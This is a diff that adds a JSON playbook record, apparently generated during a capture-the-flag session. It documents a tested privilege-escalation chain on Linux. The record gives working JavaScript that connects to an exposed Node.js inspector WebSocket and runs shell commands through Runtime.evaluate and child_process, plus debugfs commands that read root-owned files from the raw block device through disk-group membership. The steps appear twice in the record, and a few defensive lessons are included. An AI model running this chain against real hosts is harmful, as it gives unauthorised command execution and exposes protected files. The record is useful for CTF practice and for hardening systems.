@@ -1,0 +1,336 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "node-inspector-disk-group-debugfs-root",
+  "technique_id": "TECH-C18DF5AD4C7CCC2B",
+  "name": "Node.js inspector to disk-group debugfs root read",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "post_exploitation",
+  "platform": "Linux Node.js service with --inspect and a disk-group service account",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Node.js",
+    "Chrome DevTools Protocol",
+    "debugfs",
+    "Linux disk group"
+  ],
+  "description": "A Node.js process running as a second service account may expose the inspector on 127.0.0.1:9229. From a web foothold, query /json for the WebSocket debugger URL and evaluate JavaScript in the process context. This yields command execution as that service account. If the account is in the disk group, it can read raw block devices; use debugfs against the root partition to read files such as /root/root.txt without needing UID 0.",
+  "concept": "Pivot from a web shell to a Node.js service account via the inspector, then abuse disk-group membership to read root-owned files from the raw filesystem.",
+  "objective": "Pivot from a web shell to a Node.js service account via the inspector, then abuse disk-group membership to read root-owned files from the raw filesystem.",
+  "prerequisites": [],
+  "indicators": [
+    "ps aux shows node --inspect=127.0.0.1:9229 running as a service account",
+    "curl 127.0.0.1:9229/json returns a webSocketDebuggerUrl",
+    "The service account belongs to group 6(disk)",
+    "lsblk shows the root filesystem on a raw partition such as /dev/nvme0n1p1"
+  ],
+  "flag_method": {
+    "method": "Read /root/root.txt with debugfs from the root block device.",
+    "location": "Root filesystem raw partition",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "The Node.js inspector is a remote-code-execution interface; never expose it in production.",
+    "require is often undefined in the inspector console; process.mainModule.require usually works.",
+    "Loopback-only services are reachable after any local foothold.",
+    "Membership in the disk group is equivalent to raw filesystem read access and often root file disclosure.",
+    "debugfs reads files outside normal pathname permission checks."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced on a Node.js target: connected to 127.0.0.1:9229 via the inspector WebSocket, executed commands as pipelinesvc, confirmed group 6(disk), and read /root/root.txt with debugfs on /dev/nvme0n1p1.",
+    "evidence": "Runtime.evaluate returned uid=995(pipelinesvc) groups=...,6(disk); debugfs output contained the root flag (redacted here).",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:08:17.979092+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced on a Node.js target: connected to 127.0.0.1:9229 via the inspector WebSocket, executed commands as pipelinesvc, confirmed group 6(disk), and read /root/root.txt with debugfs on /dev/nvme0n1p1. Runtime.evaluate returned uid=995(pipelinesvc) groups=...,6(disk); debugfs output contained the root flag (redacted here).",
+  "when": {
+    "signals": [
+      "Web foothold can reach localhost",
+      "A Node.js process exposes the inspector on a loopback port",
+      "Privilege escalation target has disk group membership"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find-inspector",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the Node.js inspector",
+      "action": "From the foothold, inspect the process list and loopback listeners. Look for node --inspect=127.0.0.1:9229 and identify the service account running it. Query /json for the debugger metadata.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "ps auxww | grep -E 'node|inspect'; curl -s http://127.0.0.1:9229/json",
+      "commands": [
+        {
+          "shell": "ps auxww | grep -E 'node|inspect'; curl -s http://127.0.0.1:9229/json",
+          "description": "",
+          "expected": "A webSocketDebuggerUrl and the target process title."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A webSocketDebuggerUrl and the target process title.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try common inspector ports 9229, 9230, and 5858, and check for --inspect-brk.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "connect-websocket",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Connect to the inspector WebSocket",
+      "action": "Use a local Node.js script (Node 18+ has global WebSocket; Node 22 is stable) to fetch /json and open the webSocketDebuggerUrl. Send Runtime.enable, then Runtime.evaluate. Use process.mainModule.require because require is often undefined in the inspector's global context.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const list = await (await fetch('http://127.0.0.1:9229/json')).json();\nconst ws = new WebSocket(list[0].webSocketDebuggerUrl);\nlet id=0; const pending=new Map();\nws.onmessage=e=>{const m=JSON.parse(e.data); if(m.id&&pending.has(m.id)){pending.get(m.id)(m);pending.delete(m.id);}};\nconst send=(method,params)=>new Promise(r=>{const i=++id;pending.set(i,r);ws.send(JSON.stringify({id:i,method,params}));});\nawait new Promise((r,j)=>{ws.onopen=r;ws.onerror=j;});\nawait send('Runtime.enable',{});\nconst expr=\"process.mainModule.require('child_process').execSync('id').toString()\";\nconst out=await send('Runtime.evaluate',{expression:expr,returnByValue:true,awaitPromise:true});\nconsole.log(JSON.stringify(out));\nws.close();",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Command output showing the inspector process's uid and groups.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Node lacks global WebSocket, run a TCP proxy to the inspector and use a local WebSocket client; set the Host header to 127.0.0.1:9229.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "check-disk-group",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Check for disk group membership and root partition",
+      "action": "Evaluate id and lsblk. Group 6(disk) permits raw block-device access. Identify the partition mounted at / (often /dev/nvme0n1p1 or /dev/sda1).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const cmd=\"id; lsblk; df -h /\";\nconst expr=\"process.mainModule.require('child_process').execSync(\"+JSON.stringify(cmd)+\").toString()\";",
+      "language": "javascript",
+      "tool": "",
+      "expected": "uid=... groups=...,6(disk) and the root partition device.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/mounts or findmnt -no SOURCE / if lsblk is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-root-file-with-debugfs",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Read root files directly from the block device",
+      "action": "Use debugfs to read the root file from the ext filesystem on the raw partition. This bypasses pathname permissions because the disk group can open the block device directly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const cmd='debugfs -R \"cat /root/root.txt\" /dev/nvme0n1p1 2>&1';\nconst expr=\"process.mainModule.require('child_process').execSync(\"+JSON.stringify(cmd)+\").toString()\";",
+      "language": "javascript",
+      "tool": "",
+      "expected": "debugfs prints the contents of /root/root.txt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Confirm the filesystem type with blkid; use the matching debug tool (debugfs for ext, xfs_db for XFS).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find-inspector",
+      "order": 1,
+      "phase": "recon",
+      "title": "Find the Node.js inspector",
+      "action": "From the foothold, inspect the process list and loopback listeners. Look for node --inspect=127.0.0.1:9229 and identify the service account running it. Query /json for the debugger metadata.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "ps auxww | grep -E 'node|inspect'; curl -s http://127.0.0.1:9229/json",
+      "commands": [
+        {
+          "shell": "ps auxww | grep -E 'node|inspect'; curl -s http://127.0.0.1:9229/json",
+          "description": "",
+          "expected": "A webSocketDebuggerUrl and the target process title."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A webSocketDebuggerUrl and the target process title.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try common inspector ports 9229, 9230, and 5858, and check for --inspect-brk.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "connect-websocket",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Connect to the inspector WebSocket",
+      "action": "Use a local Node.js script (Node 18+ has global WebSocket; Node 22 is stable) to fetch /json and open the webSocketDebuggerUrl. Send Runtime.enable, then Runtime.evaluate. Use process.mainModule.require because require is often undefined in the inspector's global context.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const list = await (await fetch('http://127.0.0.1:9229/json')).json();\nconst ws = new WebSocket(list[0].webSocketDebuggerUrl);\nlet id=0; const pending=new Map();\nws.onmessage=e=>{const m=JSON.parse(e.data); if(m.id&&pending.has(m.id)){pending.get(m.id)(m);pending.delete(m.id);}};\nconst send=(method,params)=>new Promise(r=>{const i=++id;pending.set(i,r);ws.send(JSON.stringify({id:i,method,params}));});\nawait new Promise((r,j)=>{ws.onopen=r;ws.onerror=j;});\nawait send('Runtime.enable',{});\nconst expr=\"process.mainModule.require('child_process').execSync('id').toString()\";\nconst out=await send('Runtime.evaluate',{expression:expr,returnByValue:true,awaitPromise:true});\nconsole.log(JSON.stringify(out));\nws.close();",
+      "language": "javascript",
+      "tool": "",
+      "expected": "Command output showing the inspector process's uid and groups.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If Node lacks global WebSocket, run a TCP proxy to the inspector and use a local WebSocket client; set the Host header to 127.0.0.1:9229.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "check-disk-group",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Check for disk group membership and root partition",
+      "action": "Evaluate id and lsblk. Group 6(disk) permits raw block-device access. Identify the partition mounted at / (often /dev/nvme0n1p1 or /dev/sda1).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const cmd=\"id; lsblk; df -h /\";\nconst expr=\"process.mainModule.require('child_process').execSync(\"+JSON.stringify(cmd)+\").toString()\";",
+      "language": "javascript",
+      "tool": "",
+      "expected": "uid=... groups=...,6(disk) and the root partition device.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /proc/mounts or findmnt -no SOURCE / if lsblk is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-root-file-with-debugfs",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Read root files directly from the block device",
+      "action": "Use debugfs to read the root file from the ext filesystem on the raw partition. This bypasses pathname permissions because the disk group can open the block device directly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "const cmd='debugfs -R \"cat /root/root.txt\" /dev/nvme0n1p1 2>&1';\nconst expr=\"process.mainModule.require('child_process').execSync(\"+JSON.stringify(cmd)+\").toString()\";",
+      "language": "javascript",
+      "tool": "",
+      "expected": "debugfs prints the contents of /root/root.txt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Confirm the filesystem type with blkid; use the matching debug tool (debugfs for ext, xfs_db for XFS).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "node",
+    "python3",
+    "lsblk",
+    "debugfs"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:08:17.979409+00:00",
+  "updated_at": "2026-12-02T07:27:30.991489+00:00"
+}
